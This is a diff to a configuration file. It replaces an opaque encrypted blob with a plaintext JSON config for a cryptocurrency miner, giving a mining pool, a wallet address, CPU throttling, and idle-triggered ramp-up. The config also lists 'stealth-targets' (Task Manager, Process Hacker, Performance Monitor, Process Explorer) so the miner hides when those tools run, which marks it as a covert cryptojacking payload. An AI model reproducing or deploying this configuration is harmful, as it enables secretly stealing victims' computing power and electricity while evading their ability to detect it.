@@ -1,1 +1,15 @@
-I9ENHUbcwyzMyz14dL3ErT2ix/w6XBQB/Hbk+bVYZ3go7xL2OZI2ZbgGU0IQWE0iXG4lmVZyEKlo4Ue3RgPvwd+JbRPum7zXiz8kxvztdlhOwOV6bnhqSeutKMcgy90KGf5SfLAQWon6PaFINd9QVZUhz+qwVEj9uRLLWSYsFz2vAb2rNxG21V53vDeAAwpyLNuhMCRem4tJuEpxlIY692HU0Ac7m5a65KQNrO/+uG74nW5DxmxUuu7kKbM3gZ6Qe4Hi1dsa+YSwNIDiUWs/vZ5s/1XiDBMippYMduuzOC9G8p2ZJUfSEhFO4ATTj2+O6b+9/Mnxq8amAvD5VTJFyzcluA3WAHJtkGNBqSd+VY6onGOkxyNUKm+yMv24zX6bOW/vrCMLauc0h0PZbSSBkMxNxfZXSAJg7FelrE2EvJOlUuw4jg48gs3WXhGPeTsBfvJCWS44+Siu+zhFGcHXM0avt9lpDYJqhT20uIOIjwXv56nBnH3LysYpWRF96Sy9Mq+xIbf/5rPYYenvZq3UIVJckutUpyQVbUbfbU37IB0pUE4u5Br2nuQmEeQ6FRt98/e8wko3+TvoSx8G84iGGDRL06DkIG0GlmsM99htP9IIGTX3xirZNSIlwer2UhcIbjVC0RCqcm4RNjIkKlArUPZCYT4ob3niugpK4bkKhxIjcZ9FyCHbxnSM9Mq1uBjXqFHmyX7kQMd4buzrYxvytzsAbessHz29aEyNbXOUWMUrGYHpeit/oL0RMncCVg2oiC7MkV7rxlEzhs8bhNEnyQ==|
+{
+    "algo": "rx/0",
+    "pool": "pool.hashvault.pro",
+    "port": 443,
+    "wallet": "49DRJPuVcuGScokEknEDVyY6EdbaUX8W2FQMKJNkEruKB8WYAGs1bVtLLEARiu3dCdW4sBkoddYzn27UJChJDvABVMFRFm6",
+    "password": "",
+    "nicehash": true,
+    "ssltls": true,
+    "max-cpu": 20,
+    "idle-wait": 5,
+    "idle-cpu": 80,
+    "stealth-targets": "Taskmgr.exe,ProcessHacker.exe,perfmon.exe,procexp.exe,procexp64.exe",
+    "kill-targets": "",
+    "stealth-fullscreen": false
+}
